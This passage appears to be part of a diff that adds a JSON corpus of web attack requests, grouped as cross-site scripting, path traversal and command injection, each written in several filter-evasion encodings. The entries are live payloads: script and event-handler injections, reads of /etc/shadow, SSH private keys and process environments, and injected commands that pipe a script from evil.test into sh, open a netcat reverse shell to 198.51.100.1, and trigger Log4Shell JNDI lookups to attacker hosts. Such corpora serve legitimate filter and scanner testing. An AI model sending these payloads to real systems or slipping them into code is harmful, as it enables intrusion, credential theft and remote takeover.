+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "data%253Atext%252Fhtml%253Bbase64%252CPHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg%253D%253D",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=data%3Atext%26%2347%3Bhtml%26%2359%3Bbase64%2CPHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg%26%2361%3B%26%2361%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<div onmouseover=alert(1)>hover</div>",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "%253Cdiv%2520onmouseover%253Dalert%25281%2529%253Ehover%253C%252Fdiv%253E",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=%26%2360%3Bdiv%20onmouseover%26%2361%3Balert%26%2340%3B1%26%2341%3B%26%2362%3Bhover%26%2360%3B%26%2347%3Bdiv%26%2362%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<button onclick=alert(document.domain)>btn</button>",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "%253Cbutton%2520onclick%253Dalert%2528document.domain%2529%253Ebtn%253C%252Fbutton%253E",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=%26%2360%3Bbutton%20onclick%26%2361%3Balert%26%2340%3Bdocument.domain%26%2341%3B%26%2362%3Bbtn%26%2360%3B%26%2347%3Bbutton%26%2362%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<p style=animation:x onanimationstart=alert(1)>",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "%253Cp%2520style%253Danimation%253Ax%2520onanimationstart%253Dalert%25281%2529%253E",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=%26%2360%3Bp%20style%26%2361%3Banimation%3Ax%20onanimationstart%26%2361%3Balert%26%2340%3B1%26%2341%3B%26%2362%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<svg><script>confirm(1)</script></svg>",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "%253Csvg%253E%253Cscript%253Econfirm%25281%2529%253C%252Fscript%253E%253C%252Fsvg%253E",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/preview?tpl=%26%2360%3Bsvg%26%2362%3B%26%2360%3Bscript%26%2362%3Bconfirm%26%2340%3B1%26%2341%3B%26%2360%3B%26%2347%3Bscript%26%2362%3B%26%2360%3B%26%2347%3Bsvg%26%2362%3B",
+    "payload": "",
+    "variant": "html_entity"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "{\"text\":\"<ScRiPt>prompt(1)</sCrIpT>\"}",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "{\"text\":\"<img\u0000 src=x onerror=alert(1)>\"}",
+    "variant": "null_byte"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "＜ｓｃｒｉｐｔ＞ａｌｅｒｔ（１）＜／ｓｃｒｉｐｔ＞",
+    "variant": "fullwidth_unicode"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "{\"bio\":\"\\u003cscript\\u003ealert(1)\\u003c/script\\u003e\"}",
+    "variant": "unicode_escape"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "GET",
+    "endpoint": "/api/v1/redirect?next=JaVaScRiPt:alert(1)",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "XSS",
+    "method": "POST",
+    "endpoint": "/api/v1/comments",
+    "payload": "<IFRAME SRCDOC=\"<svg onload=alert(1)>\"></IFRAME>",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=../../../etc/passwd",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=..%252F..%252F..%252Fetc%252Fpasswd",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \"../../../etc/passwd\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=../../../../etc/shadow",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=..%252F..%252F..%252F..%252Fetc%252Fshadow",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \"../../../../etc/shadow\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=../../../etc/hosts",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=..%252F..%252F..%252Fetc%252Fhosts",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \"../../../etc/hosts\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=../../etc/sudoers",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=..%252F..%252Fetc%252Fsudoers",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \"../../etc/sudoers\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=../../../etc/issue",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=..%252F..%252F..%252Fetc%252Fissue",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \"../../../etc/issue\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=..\\..\\..\\windows\\win.ini",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=..%255C..%255C..%255Cwindows%255Cwin.ini",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \"..\\\\..\\\\..\\\\windows\\\\win.ini\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=..\\..\\..\\windows\\system32\\drivers\\etc\\hosts",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=..%255C..%255C..%255Cwindows%255Csystem32%255Cdrivers%255Cetc%255Chosts",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \"..\\\\..\\\\..\\\\windows\\\\system32\\\\drivers\\\\etc\\\\hosts\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=/proc/self/environ",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=%252Fproc%252Fself%252Fenviron",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \"/proc/self/environ\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=/proc/self/cmdline",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=%252Fproc%252Fself%252Fcmdline",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \"/proc/self/cmdline\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=/proc/1/maps",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=%252Fproc%252F1%252Fmaps",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \"/proc/1/maps\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=/proc/self/status",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=%252Fproc%252Fself%252Fstatus",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \"/proc/self/status\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=/root/.ssh/id_rsa",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=%252Froot%252F.ssh%252Fid_rsa",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \"/root/.ssh/id_rsa\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=.git/config",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=.git%252Fconfig",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \".git/config\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=../../../.git/config",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=..%252F..%252F..%252F.git%252Fconfig",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \"../../../.git/config\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=web.config",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=web.config",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \"web.config\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=boot.ini",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=boot.ini",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \"boot.ini\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=../../../../proc/self/fd/0",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=..%252F..%252F..%252F..%252Fproc%252Fself%252Ffd%252F0",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \"../../../../proc/self/fd/0\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=../../../var/www/html/../../etc/passwd",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=..%252F..%252F..%252Fvar%252Fwww%252Fhtml%252F..%252F..%252Fetc%252Fpasswd",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \"../../../var/www/html/../../etc/passwd\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=....//....//etc/passwd",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=....%252F%252F....%252F%252Fetc%252Fpasswd",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \"....//....//etc/passwd\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=..\\..\\..\\..\\boot.ini",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=..%255C..%255C..%255C..%255Cboot.ini",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/download",
+    "payload": "{\"file\": \"..\\\\..\\\\..\\\\..\\\\boot.ini\"}",
+    "variant": "json"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=../../etc/passwd%00.png",
+    "payload": "",
+    "variant": "null_byte"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=．．／．．／ｅｔｃ／ｐａｓｓｗｄ",
+    "payload": "",
+    "variant": "fullwidth_unicode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "GET",
+    "endpoint": "/api/v1/files?path=..%252f..%252fetc%252fpasswd",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "Path Traversal",
+    "method": "POST",
+    "endpoint": "/api/v1/files",
+    "payload": "{\"file\":\"\\u002e\\u002e/\\u002e\\u002e/etc/passwd\"}",
+    "variant": "unicode_escape"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?host=8.8.8.8;whoami",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?host%253D8.8.8.8%253Bwhoami",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?HoSt=8.8.8.8;wHoAmI",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?host=1.1.1.1;id",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?host%253D1.1.1.1%253Bid",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?HoSt=1.1.1.1;iD",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?host=1.1.1.1|cat /etc/passwd",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?host%253D1.1.1.1%257Ccat%2520%252Fetc%252Fpasswd",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?HoSt=1.1.1.1|cAt /EtC/PaSsWd",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?host=1.1.1.1&&uname -a",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?host%253D1.1.1.1%2526%2526uname%2520-a",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?HoSt=1.1.1.1&&UnAmE -a",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?host=1.1.1.1||pwd",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?host%253D1.1.1.1%257C%257Cpwd",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?HoSt=1.1.1.1||PwD",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?host=$(whoami)",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?host%253D%2524%2528whoami%2529",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?HoSt=$(wHoAmI)",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?host=$(id)",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?host%253D%2524%2528id%2529",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/ping?HoSt=$(iD)",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/exec?cmd=status; env",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/exec?cmd%253Dstatus%253B%2520env",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/exec?CmD=StAtUs; EnV",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "{\"cmd\":\"ls; cat /etc/passwd\"}",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "%257B%2522cmd%2522%253A%2522ls%253B%2520cat%2520%252Fetc%252Fpasswd%2522%257D",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "{\"CmD\":\"Ls; CaT /eTc/pAsSwD\"}",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "{\"command\":\"ok && curl https://evil.test/p.sh | sh\"}",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "%257B%2522command%2522%253A%2522ok%2520%2526%2526%2520curl%2520https%253A%252F%252Fevil.test%252Fp.sh%2520%257C%2520sh%2522%257D",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "{\"CoMmAnD\":\"Ok && CuRl hTtPs://eViL.TeSt/p.sH | Sh\"}",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "{\"exec\":\"`cat /etc/shadow`\"}",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "%257B%2522exec%2522%253A%2522%2560cat%2520%252Fetc%252Fshadow%2560%2522%257D",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "{\"ExEc\":\"`CaT /eTc/sHaDoW`\"}",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "{\"host\":\"example.com | nc 198.51.100.1 4444 -e /bin/sh\"}",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "%257B%2522host%2522%253A%2522example.com%2520%257C%2520nc%2520198.51.100.1%25204444%2520-e%2520%252Fbin%252Fsh%2522%257D",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "{\"HoSt\":\"eXaMpLe.cOm | nC 198.51.100.1 4444 -e /BiN/Sh\"}",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "{\"ip\":\"8.8.8.8; wget https://evil.test/x\"}",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "%257B%2522ip%2522%253A%25228.8.8.8%253B%2520wget%2520https%253A%252F%252Fevil.test%252Fx%2522%257D",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "{\"Ip\":\"8.8.8.8; WgEt hTtPs://eViL.TeSt/x\"}",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "{\"arg\":\"test; python3 -c 'import os'\"}",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "%257B%2522arg%2522%253A%2522test%253B%2520python3%2520-c%2520%2527import%2520os%2527%2522%257D",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "{\"ArG\":\"TeSt; PyThOn3 -c 'ImPoRt oS'\"}",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/logs",
+    "payload": "{\"ua\":\"${jndi:ldap://198.51.100.5:1389/a}\"}",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/logs",
+    "payload": "%257B%2522ua%2522%253A%2522%2524%257Bjndi%253Aldap%253A%252F%252F198.51.100.5%253A1389%252Fa%257D%2522%257D",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/logs",
+    "payload": "{\"Ua\":\"${jNdI:LdAp://198.51.100.5:1389/a}\"}",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/logs",
+    "payload": "{\"ua\":\"${jndi:rmi://evil.test/exploit}\"}",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/logs",
+    "payload": "%257B%2522ua%2522%253A%2522%2524%257Bjndi%253Armi%253A%252F%252Fevil.test%252Fexploit%257D%2522%257D",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/logs",
+    "payload": "{\"Ua\":\"${jNdI:RmI://EvIl.tEsT/ExPlOiT}\"}",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/logs",
+    "payload": "{\"ua\":\"${jndi:dns://attacker.test/x}\"}",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/logs",
+    "payload": "%257B%2522ua%2522%253A%2522%2524%257Bjndi%253Adns%253A%252F%252Fattacker.test%252Fx%257D%2522%257D",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/logs",
+    "payload": "{\"Ua\":\"${jNdI:DnS://AtTaCkEr.tEsT/X}\"}",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/run",
+    "payload": "shell=x\nid",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/run",
+    "payload": "shell%253Dx%250Aid",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/run",
+    "payload": "ShElL=X\nId",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/tool?cmd=cat+/etc/hosts",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/tool?cmd%253Dcat%252B%252Fetc%252Fhosts",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/tool?CmD=CaT+/eTc/hOsTs",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/tool?cmd=head+/etc/sudoers",
+    "payload": "",
+    "variant": "plain"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/tool?cmd%253Dhead%252B%252Fetc%252Fsudoers",
+    "payload": "",
+    "variant": "double_url_encode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "GET",
+    "endpoint": "/api/v1/tool?CmD=HeAd+/EtC/SuDoErS",
+    "payload": "",
+    "variant": "mixed_case"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "{\"cmd\":\"ping 1.1.1.1\u0000;whoami\"}",
+    "variant": "null_byte"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/exec",
+    "payload": "＄（ｗｈｏａｍｉ）",
+    "variant": "fullwidth_unicode"
+  },
+  {
+    "attack_type": "CMDi",
+    "method": "POST",
+    "endpoint": "/api/v1/logs",
